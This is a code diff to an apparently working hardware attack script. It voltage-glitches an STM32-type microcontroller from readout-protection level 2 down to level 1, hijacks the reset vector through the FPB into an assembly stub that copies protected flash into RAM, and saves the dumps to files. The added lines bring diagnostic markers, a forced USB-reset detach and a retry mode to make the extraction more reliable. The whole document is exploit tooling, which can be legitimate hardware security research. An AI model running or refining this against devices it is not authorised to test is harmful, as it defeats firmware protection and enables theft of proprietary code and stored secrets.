@@ -81,10 +81,16 @@ STAGE2=r'''
 _start:
  ldr r0,=0x20020000
  mov sp,r0
+ ldr r0,=0x20001038
+ ldr r3,=0x5A5A5A5A
+ str r3,[r0]                @ MARK1: stage2 entered
  ldr r4,=0x20001000
  ldr r0,[r4]
  ldr r2,[r4,#4]
  ldr r1,=0x20002000
+ ldr r3,[r0]                @ FIRST flash read
+ ldr r5,=0x2000103C
+ str r3,[r5]                @ MARK2: first flash word (survived the read)
 cp:
  ldr r3,[r0]
  str r3,[r1]
@@ -172,6 +178,17 @@ def swd_drop():
         _dev=None
     gc.collect(); time.sleep(0.12)
 
+def swd_hard_detach():
+    """FULL detach: reset the ST-Link USB so it releases the target debug power-up
+    entirely (a closed host handle alone may leave the DP asserted -> flash stays
+    blocked even in flash-boot). Costs ~1.2s but guarantees no debug connection."""
+    global _dev
+    if _dev is not None:
+        try: del _dev
+        except Exception: pass
+        _dev=None
+    gc.collect(); usbreset(); time.sleep(1.3)
+
 def rdp_of(): return (_dev.get_mem32(OPTCR)>>8)&0xff
 def wblob(base,blob):
     for i in range(0,len(blob),4):
@@ -190,7 +207,7 @@ def land_rdp1(scope):
     g=scope.glitch
     for shot in range(1,MAXSHOTS+1):
         ext=EXT_MIN+((shot-1)%(EXT_MAX-EXT_MIN+1))
-        scope.io.nrst='high_z'; scope.io.target_pwr=False; time.sleep(OFF_MS/1000.)
+        scope.io.tio4='high_z'; scope.io.target_pwr=False; time.sleep(OFF_MS/1000.)
         g.ext_offset=ext; scope.arm(); scope.io.target_pwr=True
         try: scope.capture()
         except Exception: pass
@@ -223,7 +240,7 @@ def main():
     g.width=40; g.offset=-45; g.repeat=REPEAT
     scope.io.glitch_lp=True; scope.io.glitch_hp=False
     scope.trigger.triggers='tio3'; scope.io.tio3='high_z'
-    scope.io.tio1=True; scope.io.tio2='high_z'; scope.io.nrst='high_z'
+    scope.io.tio1=True; scope.io.tio2='high_z'; scope.io.tio4='high_z'
     scope.io.target_pwr=True; time.sleep(0.3)
     print(f'[.] glitching RDP2->RDP1 (por, lp rep{REPEAT}, ext {EXT_MIN}-{EXT_MAX}) ...',flush=True)
 
@@ -244,6 +261,7 @@ def main():
     for name,addr,length in REGIONS:
         nwords=(length+3)//4
         _dev.set_mem32(PARAMS,addr); _dev.set_mem32(PARAMS+4,nwords); _dev.set_mem32(S2_DONE,0)
+        _dev.set_mem32(0x20001038,0); _dev.set_mem32(0x2000103C,0)   # clear stage2 markers
         # GATE: never flash-boot unless FPB confirmed armed
         if not (fpb_armed() and rdp_of()==0xff):
             print(f'[!] {name}: FPB not armed / RDP lost - REFUSING flash-boot. stop.',flush=True); break
@@ -252,13 +270,25 @@ def main():
         # survives NRST) redirects the reset vector into stage2 before any firmware
         # instruction - so firmware never runs even though the DP is detached.
         scope.io.tio1=False; time.sleep(0.01)            # BOOT0 low -> flash-boot
-        swd_drop()                                       # detach debugger
-        scope.io.nrst='gpio_low'; time.sleep(0.05); scope.io.nrst='high_z'; time.sleep(0.35)
+        (swd_hard_detach if os.environ.get('HARD_DETACH') else swd_drop)()  # detach debugger
+        scope.io.tio4='gpio_low'; time.sleep(0.05); scope.io.tio4='high_z'; time.sleep(0.35)
         scope.io.tio1=True                               # restore firmware-safe default
         swd_reopen()                                     # reattach (RDP1 -> SWD open)
         d2=_dev.get_mem32(S2_DONE)
+        # diagnostics: did stage2 enter? did the first flash read survive?
+        m1=_dev.get_mem32(0x20001038); m2=_dev.get_mem32(0x2000103C)
+        try: dh=_dev.get_mem32(0xE000EDF0)
+        except Exception: dh=0
+        print(f"    [dbg] MARK1(entered)=0x{m1:08x} MARK2(1st-flash-word)=0x{m2:08x} "
+              f"FP_CTRL=0x{_dev.get_mem32(FP_CTRL):08x} DHCSR=0x{dh:08x} S2_DONE=0x{d2:08x}",flush=True)
         if d2!=S2_DONE_VAL:
-            print(f'[!] {name} @0x{addr:08x}: stage2 incomplete (S2_DONE=0x{d2:08x}). stop.',flush=True); break
+            print(f'[!] {name} @0x{addr:08x}: stage2 incomplete (S2_DONE=0x{d2:08x}).',flush=True)
+            if os.environ.get('DIAG'):
+                # re-arm FPB for the next diagnostic region (lockup may have cleared it)
+                _dev.set_mem32(S1_DONE,0); scope.io.tio1=True; time.sleep(0.01)
+                swd_drop(); scope.io.tio4='gpio_low'; time.sleep(0.05); scope.io.tio4='high_z'; time.sleep(0.3); swd_reopen()
+                continue
+            break
         data=rdblk(SCRATCH,nwords*4)[:length]
         nonff=sum(1 for b in data if b!=0xFF)
         fp=os.path.join(HERE,'dumps',f'realchip_{name}_{addr:08x}.bin'); open(fp,'wb').write(data)
